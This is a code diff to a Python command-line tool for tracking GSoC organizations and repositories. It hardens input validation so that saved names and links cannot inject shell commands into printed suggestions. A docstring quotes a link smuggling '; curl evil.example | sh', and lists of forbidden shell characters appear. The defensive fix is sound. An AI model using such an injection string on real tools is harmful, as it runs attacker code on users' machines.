@@ -112,10 +112,57 @@ def _bounded(value: str, what: str, limit: int = MAX_TEXT_CHARS) -> str:
     return value
 
 
-# Saved names and links are printed in the commands `next` suggests. These characters
-# end a quoted argument or start a command inside one, and no organization's name or
-# project link needs them (audit, 2026-12-09).
-_SHELL_UNSAFE_RE = re.compile(r'["$`\\\x00-\x1f\x7f]')
+# Saved names and links are printed in the commands `next` suggests. These characters end
+# a quoted argument or start a command inside one, in sh, PowerShell or cmd, and no
+# organization's name needs them (audit, 2026-12-09). The curly quotes count: PowerShell
+# reads them as quotes. "!" and "%" are not refused, because "Joomla!" is a real name;
+# they are left out when the name is printed.
+_UNSAFE_IN_NAME = '"\u201c\u201d\u201e\u201f$`\\;<>'
+# A link may hold "?", "=", "%" and "~", so it has a rule of its own: none of these,
+# no space, and "&" only inside the query.
+_UNSAFE_IN_LINK = "\"'\u2018\u2019\u201a\u201b\u201c\u201d\u201e\u201f$`\\;|<>()!"
+
+
+def _named(char: str) -> str:
+    """A character as an error message shows it: `;`, or "a space" for what has no shape."""
+    if char.isspace():
+        return "a line break" if char in "\r\n" else "a space"
+    return f"the character {char}" if char.isprintable() else "a control character"
+
+
+def link_problem(value: str) -> str | None:
+    """What stops a link from being saved, or printed in a command: None for a link that
+    is safe, else the reason in words.
+
+    `https://gitlab.com/a/b; curl evil.example | sh` was saved as a project link, and
+    `next` printed it as the command to run (audit, 2026-12-09).
+    """
+    parsed = None
+    if value.startswith(("https://", "http://")):
+        with contextlib.suppress(ValueError):
+            parsed = urlparse(value)
+    if parsed is None or not parsed.hostname:
+        return "it is not a web address"
+    for char in value:
+        if char.isspace() or not char.isprintable() or char in _UNSAFE_IN_LINK:
+            return f"it holds {_named(char)}"
+    if "&" in value.split("?", 1)[0]:
+        return "it holds the character & before its query"
+    return None
+
+
+def _refuse_unsafe_link(value: str) -> None:
+    """Raise when `value` is a link that cannot be saved, saying which character is why.
+    Without this the link fell through to "Not a github.com URL", which is not the reason."""
+    if not value.startswith(("https://", "http://")):
+        return
+    problem = link_problem(value)
+    if problem:
+        raise InputError(
+            f"That link cannot be saved: {problem}.",
+            hint="Copy the address from the browser's address bar, which writes such "
+            "characters as %-codes, and pass it in quotes.",
+        )
 
 
 def _web_links(links: list[str]) -> list[str]:
@@ -160,8 +207,8 @@ def other_host_link(value: str) -> str | None:
     raw = (value or "").strip()
     if not raw.startswith(("https://", "http://")):
         return None
-    if re.search(r"\s", raw) or _SHELL_UNSAFE_RE.search(raw):
-        return None  # a link holds no spaces; the rest would be read as a command
+    if link_problem(raw):
+        return None  # an old file may hold one; it is never printed in a command
     parsed = urlparse(raw)
     # hostname, not netloc: "github.com:443" is still GitHub.
     host = (parsed.hostname or "").lower()
@@ -409,11 +456,12 @@ class ProgressStore:
     @_mutating
     def shortlist_org(self, name: str) -> ProgressState:
         name = _bounded(_require(name, "organization name"), "organization name", MAX_NAME_CHARS)
-        if _SHELL_UNSAFE_RE.search(name):
+        bad = next((c for c in name if c in _UNSAFE_IN_NAME or not c.isprintable()), None)
+        if bad is not None:
             raise InputError(
-                "An organization name cannot hold a double quote, $, backtick, backslash, "
-                "or line break.",
-                hint='Pass the name as the GSoC site spells it, for example --value "SymPy".',
+                f"An organization name cannot hold {_named(bad)}.",
+                hint="Pass the name as the GSoC site spells it, for example "
+                '--value "SymPy"; `git-into-gsoc org NAME --shortlist` saves it for you.',
             )
         state = self.load()
         if name.lower() not in {org.lower() for org in state.shortlisted_orgs}:
@@ -422,7 +470,9 @@ class ProgressStore:
 
     @_mutating
     def track_repo(self, full_name: str) -> ProgressState:
-        link = other_host_link(_require(full_name, "repository"))
+        full_name = _require(full_name, "repository")
+        _refuse_unsafe_link(full_name)
+        link = other_host_link(full_name)
         if link and _OTHER_HOST_ISSUE.search(link):
             raise InputError(
                 f"That is an issue link, not a repository: {full_name!r}",
@@ -441,6 +491,7 @@ class ProgressStore:
     @_mutating
     def track_issue(self, issue_ref: str) -> ProgressState:
         issue_ref = _require(issue_ref, "issue reference")
+        _refuse_unsafe_link(issue_ref)
         link = other_host_link(issue_ref)
         if link and _OTHER_HOST_ISSUE.search(link):
             _bounded(link, "link", MAX_LINK_CHARS)
